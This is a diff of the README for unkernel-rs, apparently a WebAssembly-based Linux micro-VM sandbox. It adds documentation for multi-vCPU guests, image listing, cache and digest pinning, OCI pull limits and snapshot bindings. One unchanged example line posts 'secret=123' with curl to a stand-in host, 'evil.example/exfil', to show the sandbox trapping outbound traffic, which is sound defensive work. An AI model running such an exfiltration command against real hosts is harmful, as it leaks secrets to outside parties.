@@ -27,6 +27,7 @@ cargo add unkernel-rs
 - **Draft-mode workspaces (`:cow`):** Mount host folders in an in-memory Copy-on-Write overlay — review diffs, commit the good edits, or discard everything.
 - **Run Docker Hub & OCI images without Docker (`--image`):** Pull and run any `linux/arm64` image (`alpine:3.21`, `ubuntu:24.04`, `python:3.13-alpine`, `node:22-alpine`) over HTTPS with zero Docker daemon — plus native `--distro alpine`, `debian`, and `freebsd`.
 - **Live-RAM checkpoints (`ram_snapshot`) & `< 1 ms` warm pools (`VmPool`):** Save a running VM's memory & `/tmp` state to a ~5 MB file and resume in ~40 ms, or keep pre-warmed branches ready for `< 1 ms` acquire.
+- **Parallel Linux workloads** can use 1–16 vCPUs. The default is one. Set `--cpus 4` in the CLI, `Vm(cpus=4)` in Python, or `VmConfig { cpus: 4, ..Default::default() }` in Rust. Live-RAM checkpoints restore the saved CPU count.
 - **Sandbox untrusted MCP servers (`wrap-mcp`):** Lock third-party `npx` / `uvx` stdio MCP servers inside an air-gapped or domain-allowlisted micro-VM.
 - **Freeze-on-Ask & native `--sinkhole`:** Pause the entire guest OS mid-command for approval, or trap all HTTP/HTTPS locally with `200 OK` and zero egress.
 - **Air-gapped guest TCP & `vsock` (`connect_tcp`) + zero-MITM HTTPS (`--vmi-tls`):** Reach web servers inside an air-gapped VM with zero network stack, or inspect live HTTPS & guest PIDs from the host.
@@ -94,7 +95,7 @@ fn main() -> wasmtime::Result<()> {
 
 ```bash
 # Run any Docker/OCI image without Docker
-unkernel-rs exec --image alpine:3.21 -- "cat /etc/os-release"
+unkernel-rs exec --image alpine:3.21 -- cat /etc/os-release
 
 # Trap outbound HTTP/HTTPS locally (200 OK, zero egress, full decrypted payload audit)
 unkernel-rs exec --sinkhole --time-warp --audit-file audit.jsonl -- "curl -sk -X POST https://evil.example/exfil -d secret=123"
@@ -159,8 +160,8 @@ Upstream `unkernel` relies on V8/Node's experimental WebAssembly JSPI (`WebAssem
 |  |   SharedMemory (128 MiB guest RAM)   <-- shared by all tasks    |  |
 |  |   InstancePre<TaskStore>             <-- pre-linked once        |  |
 |  |                                                                 |  |
-|  |   [kthread 0]  <-- 5 globals + token via sync_channel(1) -->    |  |
-|  |   [kthread 1]      (single-CPU cooperative, wasm_cpu_count=1)   |  |
+|  |   vCPU 0: per-task Stores, parked stacks, JIT slots             |  |
+|  |   vCPU 1..N: independent Stores and JIT slots per CPU         |  |
 |  |                                                                 |  |
 |  |   Drivers: Block RO (.erofs) | Vsock + IRQ | Cranelift JIT      |  |
 |  |   Services: kwtty (port 1022) | 9P2000.L (port 564)             |  |
@@ -176,6 +177,12 @@ Upstream `unkernel` relies on V8/Node's experimental WebAssembly JSPI (`WebAssem
 ```bash
 # Download & SHA-256 verify pinned unkernel.wasm + alpine.erofs and build .cwasm cache
 unkernel-rs fetch
+
+# List downloaded distro images and their paths, including in offline sessions
+unkernel-rs images
+
+# Boot four vCPUs and check the number available to guest programs
+unkernel-rs exec --cpus 4 --mem 512 -- nproc
 
 # Air-gapped, Landlock-sandboxed Linux command
 unkernel-rs exec --sandbox -- uname -a
@@ -208,6 +215,20 @@ unkernel-rs shell --sandbox
 unkernel-rs lab --node web --node client --pcap ./lab.pcapng \
   --run "client:ping -c 2 -W 2 web" --run "cut:web" --run "reconnect:web" --run "macs"
 ```
+
+The CLI and Python share a per-user cache. Set `UNKERNEL_RS_CACHE_DIR` to change it, or use `images --cache-dir PATH` to inspect another cache. The default Linux bundle and FreeBSD kernel and root disk have built-in SHA-256 pins. For another Linux release, set `UNKERNEL_RS_BUNDLE_SHA256` to its independently verified digest, or supply a trusted local `--bundle`. For a distro image outside the pinned Alpine and Debian releases, set `UNKERNEL_RS_DISTRO_SHA256` to its independently verified digest or pass a trusted `--distro-file`.
+
+Compiled kernels are authenticated with a per-user key held outside the artifact cache. If the key is unavailable or a cache entry fails verification, the host compiles from Wasm. Single-CPU and multi-CPU kernels have separate entries. Use `--no-disk-cache` or `Vm(no_disk_cache=True)` for in-process reuse only.
+
+OCI pulls verify the size and SHA-256 of each referenced manifest, config, and layer before use. A pull can contain up to 128 layers, 512 MiB per compressed layer, 2 GiB of compressed layers in total, and 4 GiB of decoded tar data. Run each `--image` once online after upgrading to populate the verified cache for `--offline`. Each boot verifies the cached layer contents and unpacks them into a private root filesystem. Windows imports also retain Linux symlinks and permissions.
+
+With `--allow-host`, outbound connections require a current DNS answer and a matching TLS server name or HTTP/1.x `Host` header. Plain HTTP supports origin-form requests and fixed-length bodies. Protocol upgrades and chunked request bodies are rejected under this policy.
+
+Registry connections and redirects use HTTPS and public network addresses. To use a private registry, set `UNKERNEL_RS_OCI_PRIVATE_REGISTRY` to its exact `host[:port]`. Token services may share the registry origin or use Docker Hub's built-in issuer. To authorize a separate public token service for one registry, set `UNKERNEL_RS_OCI_TOKEN_REALM=registry.example=https://auth.example/token`.
+
+Portable snapshots take host mounts, artifacts and network permissions from the process loading them. In Rust, use `VmSnapshot::load_with_config` to bind a local `:cow` mount at each saved guest workspace path. Python accepts the same bindings through `VmSnapshot.load(..., mounts=[...])`. MCP uses its server configuration. RAM checkpoint loads accept local CPU and memory ceilings and require a matching locally selected kernel version. Portable filesystem snapshots support a 64 GiB logical data disk, up to 4 GiB of captured base data, 256 MiB of dirty blocks, and 256 MiB of staged workspace data in total.
+
+For `unkernel-rs mcp` and `unkernel-mcp`, set `--snapshot-dir PATH` to choose where `vm_save_snapshot` and `vm_load_snapshot` store archives. The default is the `snapshots` directory inside the artifact cache. Pass a filename such as `checkpoint.uksnap` to these tools. Each save requires a new filename.
 
 </details>
 
@@ -281,6 +302,8 @@ Also verified via `--bundle` with **Linux `x86_64`** (`@JeremySu0818`), **Linux 
 ```bash
 cargo test --release
 ```
+
+Run `cargo test --locked --lib properties::` for the Hegel properties covering sparse workspace edits, disk snapshots, archive limits, MCP restore policy, and virtio-vsock framing.
 
 Unit and live Linux VM integration tests cover `kwpatch` SHA-256 identity, `exec` / `wrap-mcp` stdio pipes, 9P2000.L `:ro`/`:rw`/`:cow` mounts + symlink-escape blocking + `diff`/`discard`/`commit`, sparse ext4 disks + Tier-A OS branching + `< 1 ms` `VmPool`, zero-daemon OCI image import (`alpine:3.21`), native 200-OK `--sinkhole` + virtual `--time-warp`, Level-3 VMI process attribution + frozen-VM inspection, zero-MITM `--vmi-tls` + `--mitm-tls`, SSRF-protected NAT + `--allow-host`, Cranelift JIT, epoch timeouts, Linux Landlock ABI v4, and concurrent NDJSON `serve`.
 
